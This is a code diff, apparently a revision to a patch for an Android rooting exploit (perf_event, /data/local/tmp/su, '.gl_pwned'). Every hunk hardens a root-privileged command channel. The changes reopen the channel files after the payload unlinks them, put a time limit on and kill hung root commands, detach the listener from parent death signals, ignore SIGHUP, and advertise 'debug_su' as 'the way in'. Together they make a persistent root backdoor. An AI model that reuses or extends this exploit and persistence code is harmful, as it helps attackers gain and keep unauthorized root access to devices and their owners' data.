@@ -9,7 +9,84 @@
  #include <sys/ioctl.h>
  #include <sys/mman.h>
  #include <linux/perf_event.h>
-@@ -2694,6 +2696,52 @@
+@@ -28,6 +30,7 @@
+ static char g_su_path[320]   = "/data/local/tmp/su";
+ static char g_info_path[320] = "/data/local/tmp/glroot.info";
+ static int gl_purge_artifacts(const char *dir);
++static int gl_rescue_keep_channel(void);   /* patch 0032: rescue channel */
+ static char g_pwned_path[320] = "/data/local/tmp/.gl_pwned";
+ static char g_hook_path[320] = "/data/local/tmp/glroot.hook.sh";
+ 
+@@ -2602,11 +2605,44 @@
+  *
+  * .glout/.glstate are written by root, mode 0644 -- readable by the shell, and
+  * read-only is all the client needs.  Latency is one poll interval (50 ms). */
+-static void gl_file_channel_loop(int req_fd, int out_fd, int state_fd) {
++/* RESCUE: re-open the channel files by path.
++ *
++ * The payload purges .glreq/.glout/.glstate at the end of a run, which UNLINKS
++ * the inodes this listener holds.  pread() on such an fd keeps returning the old
++ * content for ever, so the listener stays alive but answers nothing (measured
++ * 18:47: PID 25551 alive, .glpid matched, no answers).  dup2 onto the SAME fd
++ * numbers keeps the loop body untouched. */
++static void gl_reopen_channel(const char *dir, int *req, int *out, int *state) {
++  char p[400];
++  int fd;
++  const int modes[3] = {O_RDWR | O_CREAT, O_RDWR | O_CREAT | O_TRUNC, O_RDWR | O_CREAT};
++  int *slots[3] = {req, out, state};
++  static const char *const names[3] = {"/.glreq", "/.glout", "/.glstate"};
++  for (int i = 0; i < 3; i++) {
++    snprintf(p, sizeof p, "%s%s", dir, names[i]);
++    fd = open(p, modes[i], 0666);
++    if (fd >= 0) {
++      if (fd != *slots[i]) {
++        dup2(fd, *slots[i]);
++        close(fd);
++      }
++    }
++  }
++}
++
++static void gl_file_channel_loop(const char *dir, int req_fd, int out_fd,
++                                 int state_fd) {
+   char last_nonce[64] = {0};
+   int quiet = 0;
+   for (;;) {
+     char buf[4096];
++    if (gl_rescue_keep_channel()) {
++      struct stat st;
++      if (fstat(req_fd, &st) == 0 && st.st_nlink == 0) {
++        gl_reopen_channel(dir, &req_fd, &out_fd, &state_fd);
++        quiet = 0;
++      }
++    }
+     ssize_t n = pread(req_fd, buf, sizeof buf - 1, 0);
+     if (n > 0) {
+       buf[n] = 0;
+@@ -2632,7 +2668,21 @@
+           int rc = 1;
+           if (p > 0) {
+             int st = 0;
+-            waitpid(p, &st, 0);
++            /* A HUNG COMMAND MUST NOT BRICK THE CHANNEL.  This used to be
++             * waitpid(p, &st, 0), and one command that never returns (measured
++             * 2026-10-26 20:52: the handoff's trailing `su -c id`) left the
++             * listener blocked here for ever: the process stayed alive (Ss),
++             * .glreq kept being written, and nothing was ever answered again.
++             * Bounded wait, then SIGKILL the child. */
++            for (int w = 0; w < 200; w++) {
++              pid_t r = waitpid(p, &st, WNOHANG);
++              if (r != 0) break;
++              usleep(100000);
++            }
++            if (waitpid(p, &st, WNOHANG) == 0) {
++              kill(p, SIGKILL);
++              waitpid(p, &st, 0);
++            }
+             rc = WIFEXITED(st) ? WEXITSTATUS(st)
+                                : (WIFSIGNALED(st) ? 128 + WTERMSIG(st) : 1);
+           }
+@@ -2694,6 +2744,52 @@
    return removed;
  }
  
@@ -62,10 +139,11 @@
  static void gl_start_file_channel(const char *dir) {
    char req[400], out[400], state[400], live[400], pidp[400];
    snprintf(req,   sizeof req,   "%s/.glreq", dir);
-@@ -2747,6 +2795,16 @@
+@@ -2747,7 +2843,17 @@
        }
      }
      chmod(dir, 0777);
+-    gl_file_channel_loop(rf, of, sf);
 +    if (gl_rescue_keep_channel()) {
 +      prctl(PR_SET_PDEATHSIG, 0);
 +      signal(SIGHUP, SIG_IGN);
@@ -76,6 +154,7 @@
 +              "debug_su is the way in, `debug_su drop` closes it\n");
 +      for (int i = 0; i < 3; i++) { gl_rescue_heal(dir); usleep(200000); }
 +    }
-     gl_file_channel_loop(rf, of, sf);
++    gl_file_channel_loop(dir, rf, of, sf);
      _exit(0);
    }
+   if (p > 0) pr_info("file channel: listener forked pid=%d\n", (int)p);
